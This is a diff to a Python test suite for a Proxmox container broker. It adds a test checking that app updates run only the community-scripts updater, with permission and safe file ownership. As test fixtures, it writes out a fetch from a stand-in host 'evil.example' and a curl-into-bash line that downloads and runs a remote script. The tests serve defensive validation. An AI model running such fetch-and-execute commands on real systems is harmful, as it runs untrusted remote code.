@@ -321,7 +321,7 @@ def run_offline_tests():
     print("[PASS] 12. compose ps (NDJSON + JSON array) & pre/post service_diff")
 
     run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg)
-    print("\nALL 17 HOST-FREE BROKER SECURITY TESTS PASSED!")
+    print("\nALL 18 HOST-FREE BROKER SECURITY TESTS PASSED!")
 
 
 def run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg):
@@ -374,6 +374,34 @@ def run_broker_diagnostics_tests(br, ops_cfg, deny_logs_cfg):
     rc, out, _ = br.run_cmd([sys.executable, "-c", "print('A' * 200000 + 'END')"], max_bytes=4096, keep_tail=True)
     assert rc == 0 and len(out) == 4096 and out.endswith("END\n"), (rc, len(out))
     print("[PASS] 12e. Jobs run only fixed verbs, one at a time, and keep their result")
+
+    # 12f. App updates: only with permission, only the updater of the community scripts, versions before and after
+    updater = Path(tempfile.mkdtemp(prefix="ct-broker-app-")) / "update"
+    app_cfg = {**ops_cfg, "app_update": True}
+    with mock.patch.object(br, "APP_UPDATER", updater):
+        assert rejected({"verb": "app-update"}, app_cfg, ValueError), "no updater"
+        uid = mock.patch.object(br.os, "lstat", return_value=mock.Mock(st_mode=0o100755, st_uid=0))
+        for text, slug in (('export SCRIPT_SLUG="zigbee2mqtt"\nexport X="https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main"', "zigbee2mqtt"),
+                           ('bash -c "$(curl -fsSL https://github.com/tteck/Proxmox/raw/main/ct/adguard.sh)"', "adguard")):
+            updater.write_text(text)
+            with uid:
+                assert br.app_slug() == slug
+        for text in ("curl https://evil.example/ct/x.sh", "echo community-scripts", ""):
+            updater.write_text(text)
+            with uid:
+                assert rejected({"verb": "app-update"}, app_cfg, PermissionError), text
+        updater.write_text('# https://github.com/community-scripts/ProxmoxVE/raw/main/ct/demo.sh')
+        for st in (mock.Mock(st_mode=0o100777, st_uid=0), mock.Mock(st_mode=0o100755, st_uid=1000), mock.Mock(st_mode=0o120777, st_uid=0)):
+            with mock.patch.object(br.os, "lstat", return_value=st):
+                assert rejected({"verb": "app-update"}, app_cfg, PermissionError), st
+        assert rejected({"verb": "app-update"}, ops_cfg, PermissionError), "needs permission"
+        with uid, mock.patch.object(br, "app_versions", side_effect=[{"demo": "1.0"}, {"demo": "1.1"}, {}, {}]), \
+             mock.patch.object(br, "run_change", side_effect=[{"exit_code": 0}, {"exit_code": 114}]) as run:
+            res = br.handle_request({"verb": "app-update"}, app_cfg)
+            assert res["changed"] == {"demo": ["1.0", "1.1"]} and "reason" not in res, res
+            assert "PHS_SILENT=1" in run.call_args.args[2] and run.call_args.args[2][-2:] == ["bash", str(updater)]
+            assert "disk" in br.handle_request({"verb": "app-update"}, app_cfg)["reason"]
+    print("[PASS] 12f. App updates run only the community script updater, with permission")
 
     # 12b. A crash loop is unhealthy although systemctl restart succeeded. deny_logs also covers these log lines
     def fake_systemctl(state):
@@ -483,7 +511,7 @@ def run_log_consent_test():
 
     def flags(flag, old, picked=None, journal=None):
         """Log flags passed on: run `pve-mcp add` up to the enrollment script. picked: menu answer, None = --yes."""
-        args = argparse.Namespace(vmid=110, ip=None, compose=[], protect=[], ops=False, no_shell=False, yes=picked is None,
+        args = argparse.Namespace(vmid=110, ip=None, compose=[], protect=[], ops=False, no_shell=False, app_update=False, yes=picked is None,
                                   deny_logs=flag, host_fingerprint=None)
         enroll, menu = mock.Mock(side_effect=Reached), mock.Mock(return_value=picked)
         with tempfile.TemporaryDirectory() as td, contextlib.ExitStack() as stack:
@@ -491,7 +519,7 @@ def run_log_consent_test():
             for name, value in (("CONFIG_DIR", Path(td)), ("mcp_ip", lambda: "192.0.2.1"), ("tcp22", lambda _ip: "ok"),
                                 ("load_targets", lambda: {"containers": {"110": {"deny_logs": old, "journal": journal}} if old is not None else {}}),
                                 ("inspect_ct", lambda *_a: ("192.0.2.2", "web", {})), ("root_session", session),
-                                ("choose_access", lambda *_a: (False, True, {}, [], [])), ("ask", lambda *_a, **_k: True),
+                                ("choose_access", lambda *_a: (False, True, {}, [], [], False)), ("ask", lambda *_a, **_k: True),
                                 ("menu", menu), ("run_enroll_script", enroll)):
                 stack.enter_context(mock.patch.object(cli, name, value))
             stack.enter_context(mock.patch.object(sys, "stdin", mock.Mock(isatty=lambda: True)))
@@ -1141,7 +1169,7 @@ def run_live_mcp_tests():
         "list_enrolled_containers",
         "run_in_container", "restart_service", "update_container",
         "compose_action", "check_container_policy",
-        "repair_packages", "cleanup", "disk_usage", "docker_status", "job_status",
+        "repair_packages", "cleanup", "disk_usage", "docker_status", "job_status", "update_app",
     }
     assert set(tools) == expected_tools, f"Tool mismatch: {set(tools) ^ expected_tools}"
     # Verify MCP tool annotations and read-only diagnostics.
@@ -1162,7 +1190,7 @@ def run_live_mcp_tests():
         "get_pbs_task_log",
         "run_in_container", "restart_service", "update_container",
         "compose_action", "check_container_policy",
-        "repair_packages", "cleanup", "disk_usage", "docker_status", "job_status",
+        "repair_packages", "cleanup", "disk_usage", "docker_status", "job_status", "update_app",
     }
     ro_results = {}
     for name in sorted(ro_no_args):
